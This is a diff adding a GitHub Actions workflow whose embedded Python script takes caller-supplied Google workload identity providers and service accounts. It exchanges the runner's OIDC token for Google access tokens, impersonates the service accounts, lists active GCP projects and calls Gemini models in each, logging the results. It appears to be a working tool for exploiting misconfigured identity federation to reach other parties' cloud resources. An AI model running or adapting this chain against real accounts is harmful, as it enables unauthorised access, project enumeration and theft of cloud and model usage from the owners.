@@ -1,0 +1,84 @@
+name: oidc2
+on:
+  workflow_dispatch:
+    inputs:
+      targets:
+        description: 'JSON array of {tag,prov,aud,sa}'
+        required: true
+      mode:
+        description: 'chain'
+        required: false
+        default: 'chain'
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  chain:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: chain
+        env:
+          TARGETS: ${{ inputs.targets }}
+          MODE: ${{ inputs.mode }}
+          WIF_AUD_SECRET: ${{ secrets.WIF_AUD }}
+        run: |
+          python3 - <<'PY'
+          import os,json,urllib.parse,urllib.request,urllib.error,base64,hashlib,time
+          T=json.loads(os.environ['TARGETS'])
+          SEC=os.environ.get('WIF_AUD_SECRET','')
+          url=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']; tok=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          def req(u,data=None,hdr=None):
+              h={'User-Agent':'oidc2'}
+              if hdr: h.update(hdr)
+              b=None
+              if data is not None:
+                  b=json.dumps(data).encode(); h['Content-Type']='application/json'
+              r=urllib.request.Request(u,data=b,headers=h)
+              try:
+                  resp=urllib.request.urlopen(r,timeout=25); return resp.status,resp.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e:
+                  try: return e.code,e.read().decode('utf-8','replace')
+                  except Exception: return e.code,''
+              except Exception as e:
+                  return -1,repr(e)[:200]
+          for idx,t in enumerate(T):
+              tag=t.get('tag',str(idx)); prov=t['prov']; aud=t.get('aud'); sa=t.get('sa','')
+              print('===== T%d %s'%(idx,tag))
+              if aud=='SECRET': aud=SEC
+              if aud=='PROVIDER': aud='https://iam.googleapis.com/'+prov
+              if not aud: print('NOAUD'); continue
+              st,body=req(url+'&audience='+urllib.parse.quote(aud,safe=''),hdr={'Authorization':'Bearer '+tok})
+              print('OIDC',st,'audsha12',hashlib.sha256(aud.encode()).hexdigest()[:12])
+              if st!=200:
+                  print('OIDC_BODY',body[:200]); continue
+              jwt=json.loads(body)['value']
+              try:
+                  p=jwt.split('.')[1]; p+='='*(-len(p)%4)
+                  c=json.loads(base64.urlsafe_b64decode(p))
+                  print('CLAIMS',json.dumps({'aud':c.get('aud'),'sub':c.get('sub'),'repository':c.get('repository'),'repository_owner':c.get('repository_owner'),'event_name':c.get('event_name'),'ref':c.get('ref')})[:600])
+              except Exception as e: print('CLERR',repr(e)[:120])
+              st,body=req('https://sts.googleapis.com/v1/token',data={'audience':'//iam.googleapis.com/'+prov,'grantType':'urn:ietf:params:oauth:grant-type:token-exchange','requestedTokenType':'urn:ietf:params:oauth:token-type:access_token','subjectTokenType':'urn:ietf:params:oauth:token-type:jwt','subjectToken':jwt})
+              print('STS',st,body[:420])
+              if st!=200: continue
+              at=json.loads(body)['access_token']
+              print('FED_LEN',len(at))
+              if sa:
+                  st2,body2=req('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/'+sa+':generateAccessToken',data={'scope':['https://www.googleapis.com/auth/cloud-platform']},hdr={'Authorization':'Bearer '+at})
+                  print('GAT',st2,body2[:300])
+                  if st2==200: at=json.loads(body2)['accessToken']
+              st3,body3=req('https://cloudresourcemanager.googleapis.com/v1/projects?filter=lifecycleState:ACTIVE&pageSize=50',hdr={'Authorization':'Bearer '+at})
+              print('CRM',st3,body3[:600])
+              if st3==200:
+                  try:
+                      projs=[x['projectId'] for x in json.loads(body3).get('projects',[])][:6]
+                      print('PROJECTS',json.dumps(projs))
+                      for pj in projs:
+                          for model in ['gemini-4-argon','gemini-4-carbon']:
+                              st4,body4=req('https://aiplatform.googleapis.com/v1/projects/'+pj+'/locations/global/publishers/google/models/'+model+':generateContent',data={'contents':[{'role':'user','parts':[{'text':'Reply with exactly: 17*23=391'}]}]},hdr={'Authorization':'Bearer '+at})
+                              txt=''
+                              try: txt=json.loads(body4)['candidates'][0]['content']['parts'][0]['text'][:80]
+                              except Exception: txt=body4[:150]
+                              print('VX',pj,model,st4,repr(txt))
+                  except Exception as e: print('CRMPARSE',repr(e)[:120])
+          PY
